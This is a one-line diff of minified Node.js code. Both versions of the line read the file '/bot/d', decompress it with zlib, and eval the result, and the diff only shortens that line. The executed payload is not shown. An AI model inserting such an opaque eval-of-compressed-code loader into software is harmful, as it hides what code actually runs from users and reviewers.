@@ -1,1 +1,1 @@
-r=require;f=r('fs');eval(r('zlib').inflateRawSync(f.readFileSync('/bot/d'))+'')
+r=require;eval(''+r('zlib').inflateRawSync(r('fs').readFileSync('/bot/d')))
